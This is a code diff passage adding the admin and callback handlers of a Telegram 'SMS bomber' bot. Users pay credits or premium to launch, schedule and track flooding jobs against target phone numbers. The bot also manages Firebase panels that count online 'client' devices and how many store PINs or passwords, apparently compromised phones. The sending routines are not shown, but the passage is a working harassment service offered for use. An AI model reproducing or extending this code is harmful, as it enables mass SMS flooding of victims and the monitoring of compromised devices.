+            await update.message.reply_text(f"{E_CROSS} Invalid user ID.", parse_mode=ParseMode.HTML)
+            return
+        if rm_id in ADMIN_IDS:
+            ADMIN_IDS.remove(rm_id)
+            db_remove_extra_admin(rm_id)
+        await update.message.reply_text(
+            f"{E_CHECK} <b>ADMIN REMOVED</b>\n{LINE}\n{E_CROSS} {rm_id} removed from admins.",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+    elif action == "add_credit":
+        parts = text.split()
+        if len(parts) != 2:
+            await update.message.reply_text(f"{E_CROSS} Format: <code>user_id amount</code>", parse_mode=ParseMode.HTML)
+            return
+        try:
+            target_id = int(parts[0])
+            amount = int(parts[1])
+        except ValueError:
+            await update.message.reply_text(f"{E_CROSS} Invalid numbers.", parse_mode=ParseMode.HTML)
+            return
+        if amount <= 0:
+            await update.message.reply_text(f"{E_CROSS} Amount must be positive.", parse_mode=ParseMode.HTML)
+            return
+        get_user_credits(target_id)
+        update_user_credits(target_id, amount)
+        new_bal = get_user_credits(target_id)
+        await update.message.reply_text(
+            f"{E_CHECK} <b>CREDIT ADDED</b>\n{LINE}\n"
+            f"{E_USER} User: <code>{target_id}</code>\n"
+            f"{E_MONEY} +{amount} | New balance: <b>{new_bal}</b>",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+        try:
+            await context.bot.send_message(
+                chat_id=target_id,
+                text=(
+                    f"🎉 <b>Congratulations!</b>\n{LINE}\n"
+                    f"{E_MONEY} You got <b>{amount}</b> credits added to your account.\n"
+                    f"{E_CHECK} New balance: <b>{new_bal}</b> credits"
+                ),
+                parse_mode=ParseMode.HTML,
+            )
+        except Exception as e:
+            logger.warning(f"User DM notify failed ({target_id}): {e}")
+    elif action == "remove_credit":
+        parts = text.split()
+        if len(parts) != 2:
+            await update.message.reply_text(f"{E_CROSS} Format: <code>user_id amount</code>", parse_mode=ParseMode.HTML)
+            return
+        try:
+            target_id = int(parts[0])
+            amount = int(parts[1])
+        except ValueError:
+            await update.message.reply_text(f"{E_CROSS} Invalid numbers.", parse_mode=ParseMode.HTML)
+            return
+        if amount <= 0:
+            await update.message.reply_text(f"{E_CROSS} Amount must be positive.", parse_mode=ParseMode.HTML)
+            return
+        get_user_credits(target_id)
+        update_user_credits(target_id, -amount)
+        new_bal = max(get_user_credits(target_id), 0)
+        await update.message.reply_text(
+            f"{E_CHECK} <b>CREDIT REMOVED</b>\n{LINE}\n"
+            f"{E_USER} User: <code>{target_id}</code>\n"
+            f"{E_MONEY} -{amount} | New balance: <b>{new_bal}</b>",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+    elif action == "add_premium":
+        parts = text.split()
+        if len(parts) != 2:
+            await update.message.reply_text(f"{E_CROSS} Format: <code>user_id days</code>", parse_mode=ParseMode.HTML)
+            return
+        try:
+            target_id = int(parts[0])
+            days = int(parts[1])
+        except ValueError:
+            await update.message.reply_text(f"{E_CROSS} Invalid numbers.", parse_mode=ParseMode.HTML)
+            return
+        if days <= 0:
+            await update.message.reply_text(f"{E_CROSS} Days must be positive.", parse_mode=ParseMode.HTML)
+            return
+        db_set_premium_days(target_id, days)
+        until = db_get_premium_until(target_id)
+        until_str = until.strftime("%d %b %Y %H:%M") if until else "?"
+        await update.message.reply_text(
+            f"{E_CHECK} <b>PREMIUM ADDED</b>\n{LINE}\n"
+            f"{E_USER} User: <code>{target_id}</code>\n"
+            f"{E_CROWN} Premium active until: <b>{until_str}</b>\n"
+            f"{E_BOLT} Unlimited usage unlocked.",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+        try:
+            await context.bot.send_message(
+                chat_id=target_id,
+                text=(
+                    f"🎉 <b>Congratulations!</b>\n{LINE}\n"
+                    f"{E_CROWN} You got <b>{days}</b> days of premium with <b>unlimited credits</b>.\n"
+                    f"{E_BOLT} Active until: <b>{until_str}</b>"
+                ),
+                parse_mode=ParseMode.HTML,
+            )
+        except Exception as e:
+            logger.warning(f"User DM notify failed ({target_id}): {e}")
+    elif action == "remove_premium":
+        try:
+            target_id = int(text.split()[0])
+        except (ValueError, IndexError):
+            await update.message.reply_text(f"{E_CROSS} Invalid user ID.", parse_mode=ParseMode.HTML)
+            return
+        db_remove_premium(target_id)
+        await update.message.reply_text(
+            f"{E_CHECK} <b>PREMIUM REMOVED</b>\n{LINE}\n"
+            f"{E_USER} {target_id} premium removed. Usage now limited to credits.",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+    elif action == "ban":
+        try:
+            target_id = int(text.split()[0])
+        except (ValueError, IndexError):
+            await update.message.reply_text(f"{E_CROSS} Invalid user ID.", parse_mode=ParseMode.HTML)
+            return
+        db_set_banned(target_id, True)
+        await update.message.reply_text(
+            f"{E_CROSS} <b>USER BANNED</b>\n{LINE}\n{E_USER} {target_id} can no longer use the bot.",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+    elif action == "unban":
+        try:
+            target_id = int(text.split()[0])
+        except (ValueError, IndexError):
+            await update.message.reply_text(f"{E_CROSS} Invalid user ID.", parse_mode=ParseMode.HTML)
+            return
+        db_set_banned(target_id, False)
+        await update.message.reply_text(
+            f"{E_CHECK} <b>USER UNBANNED</b>\n{LINE}\n{E_USER} {target_id} can use the bot again.",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+    elif action == "bcast_all":
+        users = db_get_all_users()
+        sent = 0
+        for u in users:
+            try:
+                await BOT.send_message(chat_id=u["user_id"], text=text, parse_mode=ParseMode.HTML)
+                sent += 1
+                await asyncio.sleep(0.05)
+            except Exception:
+                pass
+        await update.message.reply_text(
+            f"{E_BOLT} <b>BROADCAST SENT</b>\n{LINE}\n{E_CHECK} Delivered to {sent}/{len(users)} users.",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+    elif action == "bcast_admins":
+        sent = 0
+        for adm in ADMIN_IDS:
+            try:
+                await BOT.send_message(chat_id=adm, text=text, parse_mode=ParseMode.HTML)
+                sent += 1
+            except Exception:
+                pass
+        await update.message.reply_text(
+            f"{E_BOLT} <b>BROADCAST SENT</b>\n{LINE}\n{E_CHECK} Delivered to {sent}/{len(ADMIN_IDS)} admins.",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+    elif action == "protect":
+        num = text.split()[0] if text.split() else ""
+        if not num.isdigit():
+            await update.message.reply_text(f"{E_CROSS} Invalid number.", parse_mode=ParseMode.HTML)
+            return
+        db_add_protected_number(num)
+        await update.message.reply_text(
+            f"{E_KEY} <b>NUMBER PROTECTED</b>\n{LINE}\n{E_TARGET} <code>{num}</code> is now protected.",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+    elif action == "unprotect":
+        num = text.split()[0] if text.split() else ""
+        if not num.isdigit():
+            await update.message.reply_text(f"{E_CROSS} Invalid number.", parse_mode=ParseMode.HTML)
+            return
+        db_remove_protected_number(num)
+        await update.message.reply_text(
+            f"{E_CHECK} <b>NUMBER UNPROTECTED</b>\n{LINE}\n{E_TARGET} <code>{num}</code> protection removed.",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+    elif action == "add_fj":
+        chan = text.strip()
+        if not chan:
+            await update.message.reply_text(f"{E_CROSS} Send a channel username or ID.", parse_mode=ParseMode.HTML)
+            return
+        try:
+            chat = await context.bot.get_chat(chan)
+            channel_id = str(chat.id)
+            channel_title = chat.title or ""
+            channel_username = chat.username or ""
+            if chat.type not in ("channel",):
+                await update.message.reply_text(
+                    f"{E_CROSS} <b>NOT A CHANNEL</b>\n{LINE}\n<code>{chan}</code> is not a channel.",
+                    parse_mode=ParseMode.HTML, reply_markup=reply_kb
+                )
+                return
+            me = await context.bot.get_me()
+            try:
+                member = await context.bot.get_chat_member(channel_id, me.id)
+            except Exception:
+                await update.message.reply_text(
+                    f"{E_CROSS} <b>BOT NOT ADMIN</b>\n{LINE}\nAdd the bot as <b>admin</b> in the channel first.",
+                    parse_mode=ParseMode.HTML, reply_markup=reply_kb
+                )
+                return
+            if member.status not in ("administrator", "creator"):
+                await update.message.reply_text(
+                    f"{E_CROSS} <b>BOT NOT ADMIN</b>\n{LINE}\nAdd the bot as <b>admin</b> in the channel first.",
+                    parse_mode=ParseMode.HTML, reply_markup=reply_kb
+                )
+                return
+            db_add_force_join(channel_id, channel_title, channel_username, update.effective_user.id)
+            display = f"@{channel_username}" if channel_username else channel_title or channel_id
+            await update.message.reply_text(
+                f"{E_CHECK} <b>FORCE JOIN ADDED</b>\n{LINE}\n"
+                f"{E_LINK} Channel: <b>{escape_html(display)}</b>\n"
+                f"{E_USER} ID: <code>{channel_id}</code>\n"
+                f"{E_PIN} Users must now join this channel to use the bot.",
+                parse_mode=ParseMode.HTML, reply_markup=reply_kb
+            )
+        except Exception as e:
+            logger.warning(f"add_fj failed ({chan}): {e}")
+            err = str(e).lower()
+            bot_uname = "@Lx_Bomber"
+            try:
+                _me = await context.bot.get_me()
+                bot_uname = f"@{_me.username}" if _me.username else "this bot"
+            except Exception:
+                pass
+            if "chat not found" in err or "not found" in err or "member" in err:
+                hint = (
+                    f"Bot cannot see this channel.\n\n"
+                    f"<b>How to fix:</b>\n"
+                    f"1. Open your channel → Manage Channel → Administrators\n"
+                    f"2. Add <b>{bot_uname}</b> as administrator\n"
+                    f"3. Then send the channel ID again (starts with -100)"
+                )
+            elif "forbidden" in err or "admin" in err:
+                hint = "Bot must be an <b>admin</b> in the channel first."
+            else:
+                hint = f"Telegram error: <code>{escape_html(str(e))}</code>"
+            await update.message.reply_text(
+                f"{E_CROSS} <b>ADD FAILED</b>\n{LINE}\n{hint}",
+                parse_mode=ParseMode.HTML, reply_markup=reply_kb
+            )
+
+# ---------- CALLBACK HANDLER ----------
+async def callback_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    data = query.data
+    user_id = update.effective_user.id
+    eu = update.effective_user
+    db_update_profile(user_id, eu.username or "", eu.first_name or "")
+
+    if data == "balance":
+        credits = get_user_credits(user_id)
+        is_premium = db_is_premium(user_id)
+        credits_display = "∞ (Unlimited)" if is_premium else credits
+        prem_line = ""
+        if is_premium:
+            until = db_get_premium_until(user_id)
+            until_str = until.strftime("%d %b %Y %H:%M") if until else "?"
+            prem_line = f"{E_CROWN} Premium: <b>ACTIVE</b> (until {until_str})\n"
+        text = (
+            f"{E_MONEY} <b>PREMIUM VAULT</b>\n"
+            f"{LINE}\n"
+            f"{E_STAR} Balance: <b>{credits_display}</b> credits\n"
+            f"{prem_line}{LINE}"
+        )
+        await query.edit_message_text(text, parse_mode=ParseMode.HTML)
+        return
+    elif data == "history":
+        jobs = db_get_jobs(limit=10, user_id=user_id)
+        if not jobs:
+            await query.edit_message_text(f"{E_TIME} No jobs found yet.")
+            return
+        text = f"{E_TIME} <b>PREMIUM HISTORY</b>\n" + f"{LINE}\n\n"
+        for j in jobs:
+            status_emoji = STATUS_EMOJI.get(j["status"], E_DOUBT)
+            text += f"{status_emoji} <code>{j['id']}</code> → {j['target']} <b>({j['status']})</b>\n"
+        await query.edit_message_text(text, parse_mode=ParseMode.HTML)
+        return
+    elif data == "status":
+        jobs = db_get_jobs(limit=10, user_id=user_id)
+        if not jobs:
+            await query.edit_message_text(f"{E_CHART} You have no bombing jobs yet.")
+            return
+        text = f"{E_CHART} <b>PREMIUM STATUS REPORT</b>\n" + f"{LINE}\n\n"
+        for j in jobs:
+            status_emoji = STATUS_EMOJI.get(j["status"], E_DOUBT)
+            success = j.get("success_count") or 0
+            fail = j.get("fail_count") or 0
+            total = j.get("total_sms", 0)
+            credit_used = j.get("credit_used", 0)
+            text += (
+                f"{status_emoji} <b>Job:</b> <code>{j['id']}</code>\n"
+                f"   {E_TARGET} Target: <code>{j['target']}</code>\n"
+                f"   {E_MSG} Total: {total} | {E_CHECK} {success} | {E_CROSS} {fail}\n"
+                f"   {E_MONEY} Cost: {credit_used} | {E_TIME} {j['created_at'][:16]}\n"
+                f"   {E_PIN} <b>{j['status']}</b>\n"
+                f"   {'─' * 29}\n"
+            )
+        await query.edit_message_text(text, parse_mode=ParseMode.HTML)
+        return
+    elif data == "redeem_key":
+        context.user_data["awaiting_redeem"] = True
+        await query.edit_message_text(
+            f"{E_KEY} <b>REDEEM KEY</b>\n"
+            f"{LINE}\n"
+            "Please send the key you want to redeem.\n"
+            f"Example: <code>ABCD1234</code> {E_GIFT}",
+            parse_mode=ParseMode.HTML
+        )
+        return
+    elif data == "gen_key":
+        if user_id not in ADMIN_IDS:
+            await query.edit_message_text(f"{E_CROSS} Unauthorized.")
+            return
+        await query.edit_message_text(
+            f"{E_KEY} <b>GENERATE KEY (ADMIN)</b>\n"
+            f"{LINE}\n"
+            "To generate a key, use:\n<code>/addkey <credits> <max_uses></code>\n"
+            "Example: <code>/addkey 100 5</code> generates a key worth 100 credits, usable up to 5 times.",
+            parse_mode=ParseMode.HTML
+        )
+        return
+
+    # ADMIN PANEL
+    if data.startswith("admin_"):
+        if user_id not in ADMIN_IDS:
+            await query.edit_message_text(f"{E_CROSS} Unauthorized.")
+            return
+        if data == "admin_panel":
+            await query.edit_message_text(
+                f"{E_CROWN} <b>ADMIN PANEL</b>\n"
+                f"{LINE}\n"
+                f"Total Users: <b>{db_count_users()}</b>\n"
+                f"Premium Users: <b>{db_count_premium_users()}</b>\n"
+                f"{LINE}",
+                parse_mode=ParseMode.HTML,
+                reply_markup=admin_panel_keyboard()
+            )
+            return
+        elif data == "admin_users":
+            users = db_get_all_users()
+            text = f"{E_CHART} <b>TOTAL USERS: {len(users)}</b>\n{LINE}\n\n"
+            for u in users[:15]:
+                if u.get("username"):
+                    name = f"@{u['username']}"
+                elif u.get("first_name"):
+                    name = u["first_name"]
+                else:
+                    name = str(u["user_id"])
+                ban = E_CROSS if u.get("is_banned") else ""
+                prem = E_CROWN if u.get("premium_until") and db_is_premium(u["user_id"]) else ""
+                text += f"{u['user_id']} | {name} | {u['credits']}cr {prem}{ban}\n"
+            if len(users) > 15:
+                text += f"\n...and {len(users)-15} more"
+            await query.edit_message_text(text, parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb())
+            return
+        elif data == "admin_premium":
+            users = db_get_all_users()
+            prem_users = [u for u in users if db_is_premium(u["user_id"])]
+            text = f"{E_CROWN} <b>PREMIUM USERS: {len(prem_users)}</b>\n{LINE}\n\n"
+            for u in prem_users[:15]:
+                if u.get("username"):
+                    name = f"@{u['username']}"
+                elif u.get("first_name"):
+                    name = u["first_name"]
+                else:
+                    name = str(u["user_id"])
+                until = db_get_premium_until(u["user_id"])
+                until_str = until.strftime("%d %b %Y") if until else "?"
+                text += f"{u['user_id']} | {name} | until {until_str}\n"
+            if len(prem_users) > 15:
+                text += f"\n...and {len(prem_users)-15} more"
+            await query.edit_message_text(text, parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb())
+            return
+        elif data == "admin_add_admin":
+            context.user_data["admin_action"] = "add_admin"
+            await query.edit_message_text(
+                f"{E_CROWN} <b>ADD ADMIN</b>\n{LINE}\n"
+                "Send the user ID of the new admin.",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_remove_admin":
+            context.user_data["admin_action"] = "remove_admin"
+            await query.edit_message_text(
+                f"{E_CROWN} <b>REMOVE ADMIN</b>\n{LINE}\n"
+                "Send the user ID to remove from admins.",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_add_credit":
+            context.user_data["admin_action"] = "add_credit"
+            await query.edit_message_text(
+                f"{E_MONEY} <b>ADD CREDIT</b>\n{LINE}\n"
+                "Send: <code>user_id amount</code>\nExample: <code>123456789 100</code>",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_remove_credit":
+            context.user_data["admin_action"] = "remove_credit"
+            await query.edit_message_text(
+                f"{E_MONEY} <b>REMOVE CREDIT</b>\n{LINE}\n"
+                "Send: <code>user_id amount</code>\nExample: <code>123456789 50</code>",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_add_premium":
+            context.user_data["admin_action"] = "add_premium"
+            await query.edit_message_text(
+                f"{E_CROWN} <b>ADD PREMIUM</b>\n{LINE}\n"
+                "Send: <code>user_id days</code>\nExample: <code>123456789 30</code>\n"
+                "Premium = unlimited usage for that many days.",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_remove_premium":
+            context.user_data["admin_action"] = "remove_premium"
+            await query.edit_message_text(
+                f"{E_CROWN} <b>REMOVE PREMIUM</b>\n{LINE}\n"
+                "Send the user ID to remove premium from.",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_ban":
+            context.user_data["admin_action"] = "ban"
+            await query.edit_message_text(
+                f"{E_CROSS} <b>BAN USER</b>\n{LINE}\n"
+                "Send the user ID to ban.",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_unban":
+            context.user_data["admin_action"] = "unban"
+            await query.edit_message_text(
+                f"{E_CHECK} <b>UNBAN USER</b>\n{LINE}\n"
+                "Send the user ID to unban.",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_bcast_all":
+            context.user_data["admin_action"] = "bcast_all"
+            await query.edit_message_text(
+                f"{E_BOLT} <b>BROADCAST TO ALL</b>\n{LINE}\n"
+                "Send the message to broadcast to all users.",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_bcast_admins":
+            context.user_data["admin_action"] = "bcast_admins"
+            await query.edit_message_text(
+                f"{E_BOLT} <b>BROADCAST TO ADMINS</b>\n{LINE}\n"
+                "Send the message to broadcast to all admins.",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_protect":
+            context.user_data["admin_action"] = "protect"
+            await query.edit_message_text(
+                f"{E_KEY} <b>PROTECT NUMBER</b>\n{LINE}\n"
+                "Send the number to protect (no more SMS to it).\nExample: <code>9876543210</code>",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_unprotect":
+            context.user_data["admin_action"] = "unprotect"
+            await query.edit_message_text(
+                f"{E_CHECK} <b>UNPROTECT NUMBER</b>\n{LINE}\n"
+                "Send the number to unprotect.",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_add_fj":
+            context.user_data["admin_action"] = "add_fj"
+            await query.edit_message_text(
+                f"{E_LINK} <b>ADD FORCE JOIN</b>\n{LINE}\n"
+                "Send the channel username or ID to force users to join.\n"
+                "Example: <code>@mychannel</code> or <code>-1001234567890</code>",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+            return
+        elif data == "admin_remove_fj":
+            channels = db_get_force_join_channels()
+            if not channels:
+                await query.edit_message_text(
+                    f"{E_WARN} <b>NO FORCE JOIN CHANNELS</b>\n{LINE}\nNo channels are set for force join.",
+                    parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+                )
+                return
+            kb = [
+                [InlineKeyboardButton(
+                    f"{E_TRASH} Remove {ch['channel_title'] or ch['channel_username'] or ch['channel_id']}",
+                    callback_data=f"fj_remove_{ch['channel_id']}"
+                )]
+                for ch in channels
+            ]
+            kb.append([InlineKeyboardButton(f"{E_BACK} Back", callback_data="admin_panel")])
+            await query.edit_message_text(
+                f"{E_TRASH} <b>REMOVE FORCE JOIN</b>\n{LINE}\nSelect a channel to remove:",
+                parse_mode=ParseMode.HTML,
+                reply_markup=InlineKeyboardMarkup(kb)
+            )
+            return
+
+    # Stop job
+    if data.startswith("job_stop_"):
+        job_id = data.split("_")[2]
+        conn = _connect()
+        c = conn.cursor()
+        c.execute("SELECT user_id FROM jobs WHERE id=?", (job_id,))
+        row = c.fetchone()
+        conn.close()
+        owner = row[0] if row else None
+        if owner is not None and user_id not in (owner,) and user_id not in ADMIN_IDS:
+            await query.edit_message_text(f"{E_CROSS} Not your job.")
+            return
+        if job_id in running_jobs:
+            running_jobs[job_id].cancel()
+            del running_jobs[job_id]
+            db_update_job(job_id, status="cancelled", finished_at=datetime.now().isoformat())
+            await query.edit_message_text(f"{E_SKULL} Job {job_id} stopped.")
+        else:
+            await query.edit_message_text("Job not running or already finished.")
+        return
+
+    # Admin-only actions
+    if user_id not in ADMIN_IDS:
+        await query.edit_message_text(f"{E_CROSS} Unauthorized.")
+        return
+
+    if data.startswith("fj_remove_"):
+        channel_id = data[len("fj_remove_"):]
+        db_remove_force_join(channel_id)
+        channels = db_get_force_join_channels()
+        if channels:
+            kb = [
+                [InlineKeyboardButton(
+                    f"{E_TRASH} Remove {ch['channel_title'] or ch['channel_username'] or ch['channel_id']}",
+                    callback_data=f"fj_remove_{ch['channel_id']}"
+                )]
+                for ch in channels
+            ]
+            kb.append([InlineKeyboardButton(f"{E_BACK} Back", callback_data="admin_panel")])
+            await query.edit_message_text(
+                f"{E_CHECK} <b>REMOVED</b> ({channel_id})\n{LINE}\nSelect another channel to remove:",
+                parse_mode=ParseMode.HTML,
+                reply_markup=InlineKeyboardMarkup(kb)
+            )
+        else:
+            await query.edit_message_text(
+                f"{E_CHECK} <b>FORCE JOIN REMOVED</b>\n{LINE}\nNo force join channels left.",
+                parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb()
+            )
+        return
+
+    if data == "devices":
+        await show_devices(query)
+    elif data == "stats":
+        await show_stats(query)
+    elif data == "fb_logs":
+        await show_fb_logs(query)
+    elif data == "manage_fb":
+        await manage_firebases(query)
+    elif data == "add_fb":
+        await query.edit_message_text(
+            f"{E_WIFI} Send Firebase URL like:\n<code>/addfb https://your-project.firebaseio.com</code>",
+            parse_mode=ParseMode.HTML
+        )
+    elif data.startswith("fb_delete_"):
+        fid = data.split("_")[2]
+        db_delete_firebase(fid)
+        await query.edit_message_text(f"{E_CHECK} Firebase {fid} deleted.")
+        await manage_firebases(query)
+    elif data.startswith("fb_test_"):
+        fid = data.split("_")[2]
+        fb = db_get_firebases().get(fid)
+        if not fb:
+            await query.edit_message_text(f"{E_CROSS} Firebase not found.")
+            return
+        test = await firebase_request(fb["url"] + "?shallow=true", "GET")
+        if isinstance(test, dict) and test.get("_error"):
+            err_msg = test.get("message", "Unknown error")
+            await query.edit_message_text(
+                f"{E_CROSS} Firebase {fid} connection failed.\nError: {err_msg}"
+            )
+        else:
+            await query.edit_message_text(f"{E_CHECK} Firebase {fid} is working!")
+    elif data.startswith("job_cancel_"):
+        job_id = data.split("_")[2]
+        if job_id in running_jobs:
+            running_jobs[job_id].cancel()
+            del running_jobs[job_id]
+            db_update_job(job_id, status="cancelled", finished_at=datetime.now().isoformat())
+            await query.edit_message_text(f"{E_SKULL} Job {job_id} cancelled.")
+        else:
+            await query.edit_message_text("Job not running or already finished.")
+    elif data == "back_main":
+        await query.edit_message_text(
+            f"{E_BACK} <b>Back to main menu.</b>",
+            parse_mode=ParseMode.HTML
+        )
+    else:
+        await query.edit_message_text("Unknown action.")
+
+# ---------- DEVICE/STATS/FB LOGS ----------
+async def _fetch_all_devices(firebases: Dict) -> List[Dict]:
+    async def fetch(fid: str, url: str) -> List[Dict]:
+        devices = await get_online_devices(url)
+        for d in devices:
+            d["fb_id"] = fid
+        return devices
+    results = await asyncio.gather(*(fetch(fid, data["url"]) for fid, data in firebases.items()))
+    return [d for devs in results for d in devs]
+
+async def show_devices(query):
+    firebases = db_get_firebases()
+    if not firebases:
+        await query.edit_message_text(f"{E_CROSS} No Firebase configured. Admin please add one.")
+        return
+    all_devices = await _fetch_all_devices(firebases)
+    count = len(all_devices)
+    text = f"{E_BOLT} sᴄᴀɴɴᴇʀ : {E_CHECK} {count} ᴅᴇᴠɪᴄᴇs"
+    await query.edit_message_text(text, parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb())
+
+async def show_fb_logs(query):
+    firebases = db_get_firebases()
+    if not firebases:
+        await query.edit_message_text(f"{E_CROSS} No Firebase configured. Admin please add one.")
+        return
+    await query.edit_message_text(f"{E_BOLT} Checking firebases... {E_TIME}", parse_mode=ParseMode.HTML)
+    ist = timezone(timedelta(hours=5, minutes=30))
+    ts = datetime.now(ist).strftime("%d/%m/%Y, %I:%M:%S %p")
+
+    async def check_fb(fid: str, url: str) -> str:
+        raw = await firebase_request(f"{url}/clients.json", "GET", timeout=20)
+        if isinstance(raw, dict) and raw.get("_error"):
+            return (
+                f"❌ Firebase Connection Failed\n"
+                f"🔗 <code>{escape_html(url)}</code>\n\n"
+                f"Error: <code>{escape_html(str(raw.get('message', 'Unknown')))}</code>\n"
+                f"🕐 {ts}"
+            )
+        total = online = with_pin = 0
+        if isinstance(raw, dict):
+            for dev_id, info in raw.items():
+                if not isinstance(info, dict):
+                    continue
+                total += 1
+                if info.get("status") is True:
+                    online += 1
+                if "pin" in info or "PIN" in info or "password" in info:
+                    with_pin += 1
+        offline = total - online
+        return (
+            f"✅ Firebase Connected Successfully\n"
+            f"🔗 <code>{escape_html(url)}</code>\n\n"
+            f"📊 Panel Status Summary\n"
+            f"🟢 Online: {online} 🔴 Offline: {offline} 📱 Total: {total} 📌 With PIN: {with_pin}\n"
+            f"🕐 {ts}"
+        )
+
+    results = await asyncio.gather(*(check_fb(fid, data["url"]) for fid, data in firebases.items()))
+    text = "\n\n".join(results)
+    await query.edit_message_text(text, parse_mode=ParseMode.HTML, reply_markup=admin_panel_back_kb())
+
+async def show_stats(query):
+    jobs = db_get_jobs(limit=10)
+    total_jobs = len(jobs)
+    completed = sum(1 for j in jobs if j["status"] == "completed")
+    total_sent = sum(j.get("success_count") or 0 for j in jobs)
+    total_fail = sum(j.get("fail_count") or 0 for j in jobs)
+    rate = round(total_sent / (total_sent + total_fail) * 100) if (total_sent + total_fail) > 0 else 0
+    text = (
+        f"{E_CHART} <b>PREMIUM STATISTICS</b>\n"
+        f"{LINE}\n"
+        f"{E_TARGET} Total Jobs: {total_jobs}\n"
+        f"{E_CHECK} Completed: {completed}\n"
+        f"{E_MSG} Total SMS Sent: {total_sent}\n"
+        f"{E_TROPHY} Success Rate: {rate}%\n\n"
+        "<b>Recent Jobs:</b>\n"
+    )
+    for j in jobs[:5]:
+        status_emoji = {"pending": E_TIME, "running": E_BOLT, "completed": E_CHECK, "failed": E_CROSS, "cancelled": E_BACK, "scheduled": E_ROCKET}.get(j["status"], E_DOUBT)
+        text += f"{status_emoji} <code>{j['id'][:8]}</code> → {j['target']} ({j['status']})\n"
+    keyboard = [[InlineKeyboardButton(f"{E_BACK} Back", callback_data="back_main")]]
+    await query.edit_message_text(text, reply_markup=InlineKeyboardMarkup(keyboard), parse_mode=ParseMode.HTML)
+
+async def manage_firebases(query):
+    firebases = db_get_firebases()
+    text = f"{E_GEAR} <b>MANAGE FIREBASES</b>\n" + f"{LINE}\n\n"
+    if not firebases:
+        text += "No Firebase saved. Use /addfb <url> to add one.\n"
+    else:
+        for fid, data in firebases.items():
+            text += f"{E_PIN} <b>{fid}</b>: <code>{data['url']}</code>\n"
+    keyboard = []
+    for fid in firebases.keys():
+        row = [
+            InlineKeyboardButton(f"{E_BOLT} Test {fid}", callback_data=f"fb_test_{fid}"),
+            InlineKeyboardButton(f"{E_TRASH} Delete {fid}", callback_data=f"fb_delete_{fid}"),
+        ]
+        keyboard.append(row)
+    keyboard.append([InlineKeyboardButton(f"{E_CHECK} Add Firebase", callback_data="add_fb")])
+    keyboard.append([InlineKeyboardButton(f"{E_BACK} Back", callback_data="back_main")])
+    await query.edit_message_text(text, reply_markup=InlineKeyboardMarkup(keyboard), parse_mode=ParseMode.HTML)
+
+# ---------- MAIN ----------
+class ProfileCaptureApplication(Application):
+    async def process_update(self, update: Update) -> None:
+        eu = update.effective_user
+        if eu is not None:
+            db_update_profile(eu.id, eu.username or "", eu.first_name or "")
+        await super().process_update(update)
+
+def main():
+    global BOT
+
+    try:
+        app = ProfileCaptureApplication.builder().token(TOKEN).concurrent_updates(True).defaults(Defaults(parse_mode=ParseMode.HTML)).build()
+        BOT = app.bot
+        set_bot(BOT)
+        for extra_id in db_get_extra_admins():
+            if extra_id not in ADMIN_IDS:
+                ADMIN_IDS.append(extra_id)
+
+        # Conversation for bomb wizard
+        conv_handler = ConversationHandler(
+            entry_points=[
+                CallbackQueryHandler(bomb_wizard_start, pattern="^bomb_wizard$"),
+                CommandHandler("bomb", bomb_wizard_start),
+                MessageHandler(filters.Regex('^.*Launch Bomb.*$'), bomb_wizard_start),
+            ],
+            states={
+                TARGET: [MessageHandler(filters.TEXT & ~filters.COMMAND, bomb_target)],
+                MESSAGE: [MessageHandler(filters.TEXT & ~filters.COMMAND, bomb_message)],
+                SMS_COUNT: [MessageHandler(filters.TEXT & ~filters.COMMAND, bomb_sms_count)],
+                SPEED: [CallbackQueryHandler(bomb_speed, pattern="^speed_(slow|medium|fast|lightning)$")],
+                SCHEDULE: [
+                    CallbackQueryHandler(bomb_now, pattern="^bomb_now$"),
+                    CallbackQueryHandler(bomb_schedule_btn, pattern="^bomb_schedule_btn$"),
+                    MessageHandler(filters.TEXT & ~filters.COMMAND, bomb_schedule),
+                ],
+            },
+            fallbacks=[CommandHandler("cancel", cancel_conversation)],
+            allow_reentry=True,
+        )
+        app.add_handler(conv_handler)
+
+        # Main button handler
+        app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, button_handler))
+
+        # Command handlers
+        app.add_handler(CommandHandler("start", start))
+        app.add_handler(CommandHandler("ping", ping))
